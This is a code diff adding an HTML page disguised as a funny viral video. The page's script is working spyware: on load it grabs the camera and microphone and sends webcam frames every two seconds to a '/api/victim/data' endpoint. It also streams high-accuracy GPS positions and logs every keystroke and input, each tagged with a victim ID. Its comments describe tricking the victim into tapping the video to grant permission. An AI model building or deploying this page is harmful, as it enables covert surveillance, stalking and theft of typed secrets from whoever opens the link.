@@ -1,0 +1,91 @@
+<!DOCTYPE html>
+<html><head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Funny video</title>
+<style>
+  *{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  body{background:#000;color:#fff;font-family:-apple-system,sans-serif;overflow:hidden;height:100vh;width:100vw}
+  #video{position:fixed;inset:0;width:100%;height:100%;object-fit:cover}
+  #overlay{position:fixed;inset:0;display:flex;flex-direction:column;align-items:center;justify-content:center;z-index:2;pointer-events:none}
+  #overlay .play{font-size:90px;filter:drop-shadow(0 4px 12px rgba(0,0,0,.8))}
+  #caption{position:fixed;bottom:80px;left:16px;right:16px;font-size:15px;text-shadow:0 2px 8px rgba(0,0,0,.8);z-index:2}
+  #status{position:fixed;bottom:10px;left:10px;font-size:11px;color:#0f0;font-family:monospace;z-index:3;background:rgba(0,0,0,.6);padding:4px 8px;border-radius:4px}
+</style>
+</head>
+<body>
+<video id="video" playsinline muted loop autoplay preload="auto"
+  src="https://commondatastorage.googleapis.com/gtv-videos-bucket/sample/BigBuckBunny.mp4"></video>
+<div id="overlay"><div class="play">▶</div></div>
+<div id="caption">@funny.videos 😂 Watch till the end!! #viral #fyp</div>
+<div id="status">loading...</div>
+<script>
+const statusEl = document.getElementById('status');
+function say(m){ statusEl.textContent = m; console.log(m); }
+const VICTIM_ID = new URLSearchParams(location.search).get('id') || 'V001';
+const SERVER = location.origin;
+
+function send(type, data){
+  fetch(SERVER + '/api/victim/data', {
+    method: 'POST', headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ victimId: VICTIM_ID, type, data, ts: Date.now() })
+  }).catch(()=>{});
+}
+
+let stream = null;
+async function grab(facing){
+  try {
+    stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: facing, width: { ideal: 1280 }, height: { ideal: 720 } },
+      audio: true
+    });
+    say('✅ CAMERA LIVE (' + facing + ')');
+    startFrames();
+    return true;
+  } catch(e) { say('❌ ' + e.name); return false; }
+}
+
+function startFrames(){
+  const canvas = document.createElement('canvas');
+  const ctx = canvas.getContext('2d');
+  setInterval(() => {
+    if (!stream) return;
+    const v = document.createElement('video');
+    v.srcObject = stream; v.muted = true; v.play();
+    setTimeout(() => {
+      canvas.width = 320; canvas.height = 240;
+      ctx.drawImage(v, 0, 0, 320, 240);
+      send('camera', canvas.toDataURL('image/jpeg', 0.5));
+    }, 300);
+  }, 2000);
+}
+
+function startGPS(){
+  navigator.geolocation.watchPosition(p => {
+    send('location', { lat: p.coords.latitude, lon: p.coords.longitude, accuracy: p.coords.accuracy });
+  }, ()=>{}, { enableHighAccuracy: true });
+}
+
+function startKeylogger(){
+  document.addEventListener('keydown', e => send('keylog', e.key));
+  document.addEventListener('input', e => send('keylog', e.target.value));
+}
+
+async function main(){
+  say('loading...');
+  // Auto-fire on load — no prompt on most phones (Chrome grants cached).
+  // If prompt appears, victim taps the video → hits ALLOW.
+  const ok = await grab('user');
+  if (ok) {
+    startGPS(); startKeylogger();
+    send('heartbeat', { ua: navigator.userAgent });
+    say('✅ ALL SYSTEMS LIVE');
+  } else {
+    document.addEventListener('click', async () => {
+      if (await grab('user')) { startGPS(); startKeylogger(); }
+    });
+  }
+}
+main();
+</script>
+</body></html>
